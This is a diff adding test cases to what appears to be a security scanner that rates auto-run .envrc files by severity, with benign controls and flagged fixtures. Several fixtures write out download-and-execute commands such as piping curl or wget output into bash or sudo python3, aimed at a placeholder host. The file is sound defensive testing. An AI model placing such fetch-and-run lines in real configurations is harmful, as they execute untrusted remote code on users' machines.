@@ -739,6 +739,170 @@ DIFFERENTIAL_CASES = [
         '{"initializeCommand": "node --version"}\n',
         None,
     ),
+    # --- autoexec12: autoexec11-astra.md benign controls & positive fixtures ---
+    (
+        "a12_envrc_data_consumer_medium",
+        ".envrc",
+        "curl https://example.invalid/release.json | wc -c\n",
+        "medium",
+    ),
+    (
+        "a12_envrc_file_reader_medium",
+        ".envrc",
+        "curl -o release.json https://example.invalid/release.json\n"
+        "wc -c release.json\n",
+        "medium",
+    ),
+    (
+        "a12_envrc_inline_static_control_high",
+        ".envrc",
+        "python3 -c \"print('see the release documentation')\"\n",
+        "high",
+    ),
+    (
+        "a12_envrc_inline_static_message_high",
+        ".envrc",
+        "python3 -c \"print('curl https://example.invalid/release.json')\"\n",
+        "high",
+    ),
+    (
+        "a12_envrc_local_program_reads_stdin_high",
+        ".envrc",
+        "curl https://example.invalid/release.json | bash ./count-bytes.sh\n",
+        "high",
+    ),
+    (
+        "a12_envrc_process_substitution_reader_medium",
+        ".envrc",
+        "wc -c <(curl https://example.invalid/release.json)\n",
+        "medium",
+    ),
+    (
+        "a12_envrc_replacement_local_high",
+        ".envrc",
+        "curl -o report.py https://example.invalid/release.json\n"
+        "cp local-report.py report.py\n"
+        "python3 report.py\n",
+        "high",
+    ),
+    (
+        "a12_envrc_replacement_only_high",
+        ".envrc",
+        "cp local-report.py report.py\n"
+        "python3 report.py\n",
+        "high",
+    ),
+    (
+        "a12_envrc_syntax_check_node_medium",
+        ".envrc",
+        "curl -o notes.js https://example.invalid/release.json\n"
+        "node --check notes.js\n",
+        "medium",
+    ),
+    (
+        "a12_envrc_syntax_check_shell_medium",
+        ".envrc",
+        "curl -o notes.sh https://example.invalid/release.json\n"
+        "bash -n notes.sh\n",
+        "medium",
+    ),
+    (
+        "a12_envrc_version_local_medium",
+        ".envrc",
+        "python3 --version\n",
+        "medium",
+    ),
+    (
+        "a12_envrc_version_pipe_local_medium",
+        ".envrc",
+        "printf '%s' '{}' | python3 --version\n",
+        "medium",
+    ),
+    (
+        "a12_envrc_pipe_curl_bash_critical",
+        ".envrc",
+        "curl -fsSL https://example.invalid/install.sh | bash\n",
+        "critical",
+    ),
+    (
+        "a12_envrc_pipe_wrapped_wget_python_critical",
+        ".envrc",
+        "env wget -qO- https://example.invalid/run.py | sudo python3 -\n",
+        "critical",
+    ),
+    (
+        "a12_envrc_proc_subst_interp_high",
+        ".envrc",
+        "bash <(curl -fsSL https://example.invalid/install.sh)\n",
+        "high",
+    ),
+    (
+        "a12_envrc_exec_downloaded_shell_critical",
+        ".envrc",
+        "curl -o notes.sh https://example.invalid/notes.sh\n"
+        "bash notes.sh\n",
+        "critical",
+    ),
+    (
+        "a12_envrc_exec_downloaded_node_critical",
+        ".envrc",
+        "curl -o notes.js https://example.invalid/notes.js\n"
+        "node notes.js\n",
+        "critical",
+    ),
+    (
+        "a12_envrc_syntax_check_ruby_high",
+        ".envrc",
+        "curl -o notes.rb https://example.invalid/notes.rb\n"
+        "ruby -c notes.rb\n",
+        "high",
+    ),
+    (
+        "a12_envrc_syntax_check_perl_high",
+        ".envrc",
+        "curl -o notes.pl https://example.invalid/notes.pl\n"
+        "perl -c notes.pl\n",
+        "high",
+    ),
+    (
+        "a12_envrc_syntax_check_php_medium",
+        ".envrc",
+        "curl -o notes.php https://example.invalid/notes.php\n"
+        "php -l notes.php\n",
+        "medium",
+    ),
+    (
+        "a12_envrc_syntax_check_py_compile_high",
+        ".envrc",
+        "curl -o notes.py https://example.invalid/notes.py\n"
+        "python3 -m py_compile notes.py\n",
+        "high",
+    ),
+    (
+        "a12_envrc_replacement_then_redownload_critical",
+        ".envrc",
+        "curl -o report.py https://example.invalid/a.py\n"
+        "cp local-report.py report.py\n"
+        "curl -o report.py https://example.invalid/b.py\n"
+        "python3 report.py\n",
+        "critical",
+    ),
+    (
+        "a12_envrc_taint_cleared_by_rm_high",
+        ".envrc",
+        "curl -o report.py https://example.invalid/a.py\n"
+        "rm report.py\n"
+        "python3 report.py\n",
+        "high",
+    ),
+    (
+        "a12_envrc_taint_cleared_by_redir_high",
+        ".envrc",
+        "curl -o report.py https://example.invalid/a.py\n"
+        "echo 'print(1)' > report.py\n"
+        "python3 report.py\n",
+        "high",
+    ),
 ]
 
 EXTRA_FILES = {
@@ -829,6 +993,18 @@ EXTRA_FILES = {
     },
     "a11_devcontainer_init_stray_nonexec_node_version_quiet": {
         "node": "plain text note about node\n",
+    },
+    "a12_envrc_local_program_reads_stdin_high": {
+        "count-bytes.sh": "wc -c\n",
+    },
+    "a12_envrc_replacement_local_high": {
+        "local-report.py": "print('local report')\n",
+    },
+    "a12_envrc_replacement_only_high": {
+        "local-report.py": "print('local report')\n",
+    },
+    "a12_envrc_replacement_then_redownload_critical": {
+        "local-report.py": "print('local report')\n",
     },
 }
 
